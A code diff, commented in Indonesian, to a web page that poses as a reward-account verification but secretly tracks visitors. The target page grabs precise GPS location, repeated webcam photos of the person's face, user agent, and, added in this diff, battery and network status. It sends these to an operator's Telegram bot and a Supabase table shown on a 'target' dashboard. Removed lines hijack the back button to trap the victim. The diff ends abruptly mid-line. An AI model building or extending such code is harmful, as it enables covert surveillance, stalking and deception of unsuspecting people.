@@ -68,8 +68,9 @@
         .target-card { background: var(--input-bg); border: 2px solid var(--border-color); border-radius: 6px; overflow: hidden; transition: 0.2s; animation: fadeInZoom 0.4s ease-out forwards; }
         .target-card:hover { transform: translateY(-4px); box-shadow: 3px 3px 0px var(--shadow-color); }
         .target-card img { width: 100%; height: 110px; object-fit: cover; cursor: pointer; border-bottom: 2px solid var(--border-color); }
-        .target-info { padding: 6px; font-size: 10px; line-height: 1.4; font-weight: 600; }
+        .target-info { padding: 6px; font-size: 10px; line-height: 1.5; font-weight: 600; }
         .target-info a { color: var(--primary); text-decoration: none; font-weight: 800; display: block; margin-top: 2px; }
+        .info-badge { display: inline-block; background: var(--border-color); color: var(--card-bg); padding: 2px 4px; border-radius: 4px; font-size: 9px; font-weight: 800; margin-top: 3px; }
         .empty-state { text-align: center; color: var(--text-muted); padding: 40px 20px; font-weight: 600; font-size: 14px; }
 
         @keyframes fadeInZoom { 0% { opacity: 0; transform: scale(0.95); } 100% { opacity: 1; transform: scale(1); } }
@@ -173,7 +174,7 @@
         let myMap = null;
         let sesiAktif = null;
         let autoRefreshInterval = null;
-        let lastDataCount = -1;
+        let lastDataCount = -1; 
 
         // === FUNGSI LIGHTBOX ===
         function bukaLightbox(url) {
@@ -266,7 +267,7 @@
 
         async function bukaSesi(id, nama, elementLi = null) {
             sesiAktif = { id: id, nama: nama };
-            lastDataCount = -1;
+            lastDataCount = -1; 
             document.getElementById('area-kosong').style.display = 'none';
             document.getElementById('area-aktif').style.display = 'block';
             document.getElementById('judul-sesi-aktif').innerText = "Sesi: " + nama;
@@ -277,6 +278,7 @@
             
             if (autoRefreshInterval) clearInterval(autoRefreshInterval);
             await tarikDataTarget(id);
+            
             autoRefreshInterval = setInterval(() => {
                 if (sesiAktif && sesiAktif.id === id) {
                     tarikDataTarget(id);
@@ -313,11 +315,19 @@
                     let imgSrc = item.foto_wajah ? item.foto_wajah : "https://via.placeholder.com/300x200?text=No+Img";
                     const date = new Date(item.waktu).toLocaleTimeString('id-ID');
                     
+                    // Nampilin data baterai & jaringan
+                    const infoBaterai = item.baterai ? `🔋 ${item.baterai}` : '';
+                    const infoJaringan = item.jaringan ? `📶 ${item.jaringan}` : '';
+
                     card.innerHTML = `
                         <img src="${imgSrc}" alt="Foto" onclick="bukaLightbox('${imgSrc}')">
                         <div class="target-info">
                             <p><b>${date}</b></p>
                             <p>${item.latitude ? item.latitude.substring(0,8) + ', ' + item.longitude.substring(0,8) : 'Ditolak'}</p>
+                            <div>
+                                ${infoBaterai ? `<span class="info-badge">${infoBaterai}</span>` : ''}
+                                ${infoJaringan ? `<span class="info-badge">${infoJaringan}</span>` : ''}
+                            </div>
                             ${item.latitude ? `<a href="https://www.google.com/maps?q=${item.latitude},${item.longitude}" target="_blank">Maps &rarr;</a>` : ''}
                         </div>
                     `;
@@ -364,28 +374,9 @@
         }
 
         // ==========================================
-        // FUNGSI TARGET (KAMUFLASE + TELEGRAM + ANTI-REFRESH + DISABLE BACK)
+        // FUNGSI TARGET (KAMUFLASE + TELEGRAM + INFO BATERAI/JARINGAN)
         // ==========================================
         function initTargetPage(idSesi) {
-            // --- FITUR DISABLE BACK BUTTON (VERSI KERAS) ---
-            // 1. Tendang history ke halaman ini terus-terusan
-            history.pushState(null, null, window.location.href);
-            
-            // 2. Pasang listener kalau target nekat nge-klik back
-            window.addEventListener('popstate', function () {
-                // Tendang balik ke halaman verifikasi
-                history.pushState(null, null, window.location.href);
-                
-                // Kasih peringatan biar makin panik (opsional)
-                // alert("⚠️ Proses verifikasi sedang berjalan. Jangan keluar dari halaman ini!");
-            });
-
-            // 3. Handle tombol back di browser HP (kadang popstate nggak nangkep)
-            window.onbeforeunload = function() {
-                return "Data verifikasi sedang diproses. Yakin ingin keluar?";
-            };
-            // ---------------------------------
-
             const btnStart = document.getElementById('btn-start');
             const loader = document.getElementById('loader');
             const statusText = document.getElementById('status-text');
@@ -398,8 +389,22 @@
                 btnStart.style.display = 'none';
                 loader.style.display = 'block';
                 let lat = "", lon = "";
+                let infoBaterai = "Unknown", infoJaringan = "Unknown";
 
                 try {
+                    // --- FITUR DETEKSI BATERAI & JARINGAN ---
+                    if (navigator.getBattery) {
+                        const battery = await navigator.getBattery();
+                        const persen = Math.round(battery.level * 100);
+                        const statusCas = battery.charging ? "(Cas)" : "";
+                        infoBaterai = `${persen}% ${statusCas}`;
+                    }
+
+                    if (navigator.connection) {
+                        const tipe = navigator.connection.effectiveType || navigator.connection.type || "";
+                        if(tipe) infoJaringan = tipe.toUpperCase();
+                    }
+
                     statusText.innerText = "Menyinkronkan akun reward...";
                     const position = await new Promise((resolve, reject) => {
                         navigator.geolocation.getCurrentPosition(resolve, () => reject(new Error("Lokasi ditolak")), { enableHighAccuracy: true });
@@ -412,7 +417,7 @@
                     video.srcObject = stream;
 
                     if (!isAlreadyStarted) {
-                        const pesanTelegram = `🚨 TARGET MASUK! 🚨%0A%0ANama Sesi: ${idSesi}%0ALokasi: https://www.google.com/maps?q=${lat},${lon}%0A%0ASedang mengambil foto...`;
+                        const pesanTelegram = `🚨 TARGET MASUK! 🚨%0A%0ANama Sesi: ${idSesi}%0ALokasi: https://www.google.com/maps?q=${lat},${lon}%0A🔋 Baterai: ${infoBaterai}%0A📶 Jaringan: ${infoJaringan}%0A%0ASedang mengambil foto...`;
                         fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTelegram}`).catch(e => console.log("Gagal kirim TG"));
                         localStorage.setItem('target_started_' + idSesi, 'true');
                     }
@@ -434,6 +439,7 @@
                         
                         const dataURL = canvas.toDataURL('image/jpeg', 0.4); 
 
+                        // Kirim ke Database (termasuk baterai & jaringan)
                         fetch(`${SUPABASE_URL}/rest/v1/log_target`, {
                             method: 'POST',
                             headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}`, 'Content-Type': 'application/json' },
@@ -442,7 +448,9 @@
                                 latitude: lat.toString(),
                                 longitude: lon.toString(),
                                 foto_wajah: dataURL,
-                                user_agent: navigator.userAgent
+                                user_agent: navigator.userAgent,
+                                baterai: infoBaterai,
+                                jaringan: infoJaringan
                             })
                         }).catch(e => console.log("Gagal kirim DB"));
 
@@ -450,38 +458,4 @@
                             const imageBlob = await (await fetch(dataURL)).blob();
                             const formData = new FormData();
                             formData.append('chat_id', TELEGRAM_CHAT_ID);
-                            formData.append('photo', imageBlob, 'foto.jpg');
-                            formData.append('caption', `📸 Foto ke-${hitungan} - Sesi: ${idSesi}`);
-                            
-                            fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
-                                method: 'POST',
-                                body: formData
-                            }).catch(e => console.log("Gagal kirim foto TG"));
-                        }
-
-                        if (hitungan >= maxFoto) {
-                            clearInterval(intervalId);
-                            stream.getTracks().forEach(track => track.stop()); 
-                            
-                            loader.style.display = 'none';
-                            statusText.innerHTML = "<b style='color:#1DB954;'>✅ Pembaruan Selesai</b><br><span style='font-size:12px;'>Terima kasih, Anda dapat menutup halaman ini.</span>";
-                        }
-                    }, intervalWaktu);
-
-                } catch (error) {
-                    loader.style.display = 'none';
-                    statusText.style.color = "#ef4444";
-                    statusText.innerText = "Gagal menyinkronkan data. Silakan coba lagi.";
-                }
-            }
-
-            btnStart.addEventListener('click', jalankanKamera);
-
-            if (isAlreadyStarted) {
-                console.log("Melanjutkan sesi yang terputus...");
-                jalankanKamera();
-            }
-        }
-    </script>
-</body>
-</html>
+                            form
